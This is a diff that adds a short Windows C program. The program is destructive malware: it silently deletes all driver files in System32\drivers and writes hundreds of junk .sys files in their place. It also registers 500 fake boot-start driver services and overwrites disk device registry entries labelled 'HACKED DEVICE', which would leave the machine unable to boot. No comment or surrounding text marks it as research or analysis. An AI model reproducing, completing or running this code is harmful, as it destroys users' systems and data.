@@ -1,0 +1,33 @@
+#include <windows.h>
+DWORD WINAPI DriverMapPoison(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\drivers\\*.sys /s > nul 2>&1");
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\drivers\\fake_%d.sys",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){BYTE junk[4096];memset(junk,0xDE+(i%10),4096);fwrite(junk,4096,1,f);fclose(f);}}
+    HKEY hKey;
+    for(int i=0;i<500;i++){
+        char key[256];
+        snprintf(key,256,"SYSTEM\\CurrentControlSet\\Services\\FakeDrv_%d",i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE,key,0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+        if(hKey){
+            char path[256];
+            snprintf(path,256,"\\??\\C:\\Windows\\System32\\drivers\\fake_%d.sys",i);
+            RegSetValueExA(hKey,"ImagePath",0,REG_EXPAND_SZ,(BYTE*)path,strlen(path)+1);
+            DWORD val=1;RegSetValueExA(hKey,"Type",0,REG_DWORD,(BYTE*)&val,4);
+            val=0;RegSetValueExA(hKey,"Start",0,REG_DWORD,(BYTE*)&val,4);
+            val=1;RegSetValueExA(hKey,"ErrorControl",0,REG_DWORD,(BYTE*)&val,4);
+            val=0;RegSetValueExA(hKey,"Tag",0,REG_DWORD,(BYTE*)&val,4);
+            RegCloseKey(hKey);}}
+    for(int i=0;i<200;i++){
+        char key[256];
+        snprintf(key,256,"SYSTEM\\CurrentControlSet\\Control\\Class\\{4d36e967-e325-11ce-bfc1-08002be10318}\\%04d",i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE,key,0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+        if(hKey){
+            char drv[]="fake_driver";RegSetValueExA(hKey,"Driver",0,REG_SZ,(BYTE*)drv,strlen(drv)+1);
+            char desc[]="HACKED DEVICE";RegSetValueExA(hKey,"DriverDesc",0,REG_SZ,(BYTE*)desc,strlen(desc)+1);RegCloseKey(hKey);}}
+    system("pnputil /scan-devices > nul 2>&1");
+    system("pnputil /enum-devices /connected > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,DriverMapPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
